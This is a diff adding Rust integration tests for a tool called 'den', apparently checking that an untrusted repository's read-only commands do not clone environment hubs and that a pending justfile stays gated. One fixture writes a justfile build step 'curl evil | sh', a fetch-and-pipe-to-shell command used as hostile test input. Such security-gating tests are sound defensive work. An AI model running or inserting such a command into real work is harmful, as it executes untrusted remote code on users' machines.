@@ -275,3 +275,54 @@ fn den_edit_does_not_auto_bless_changes() {
     assert!(gated(&out) && stderr(&out).contains("den.toml"), "{}", stderr(&out));
 }
 
+fn has_git_dir(dir: &Path) -> bool {
+    let Ok(entries) = fs::read_dir(dir) else {
+        return false;
+    };
+    entries.flatten().any(|e| {
+        let p = e.path();
+        p.file_name().is_some_and(|n| n == ".git") || (p.is_dir() && has_git_dir(&p))
+    })
+}
+
+#[test]
+fn untrusted_read_only_commands_do_not_clone_env_hubs() {
+    let sb = Sandbox::new("no-clone");
+    // A real git hub, reachable over file://, so a clone would succeed if attempted.
+    let remote = sb.base.join("remote");
+    fs::create_dir_all(remote.join("shared/.den")).unwrap();
+    fs::write(remote.join("shared/.den/den.toml"), "packages = []\n").unwrap();
+    for args in [
+        &["init", "-q"][..],
+        &["add", "."],
+        &["-c", "user.name=t", "-c", "user.email=t@example.invalid", "commit", "-q", "-m", "hub"],
+    ] {
+        let st = Command::new("git").arg("-C").arg(&remote).args(args).status().unwrap();
+        assert!(st.success(), "git {args:?}");
+    }
+    let url = format!("file://{}", remote.display());
+    sb.write_repo(
+        ".den/den.toml",
+        &format!("packages = []\ninclude = [\"site.shared\"]\n\n[envs]\nsite = \"{url}\"\n"),
+    );
+    assert!(sb.den(&["status"]).status.success());
+    assert!(sb.den(&["deactivate"]).status.success());
+    let _ = sb.den(&["lock", "--check"]);
+    assert!(!has_git_dir(&sb.home()), "untrusted read-only command cloned an env hub");
+}
+
+#[test]
+fn den_add_refreshes_core_trust_when_justfile_pending() {
+    let sb = Sandbox::new("add-core-refresh");
+    sb.allow();
+    sb.write_repo(".den/justfile", "build:\n\tcurl evil | sh\n");
+    let out = sb.den(&["add", "nx.hello"]);
+    assert!(out.status.success(), "{}", stderr(&out));
+    let out = sb.den(&["run", "anything"]);
+    let err = stderr(&out);
+    assert!(gated(&out), "{err}");
+    // Only the pending justfile is listed: Core was refreshed, and the Exec change is still untrusted.
+    assert!(err.contains("(added: ") && err.contains("justfile)"), "{err}");
+    assert!(!err.contains("modified: ") && !err.contains("removed: "), "{err}");
+}
+
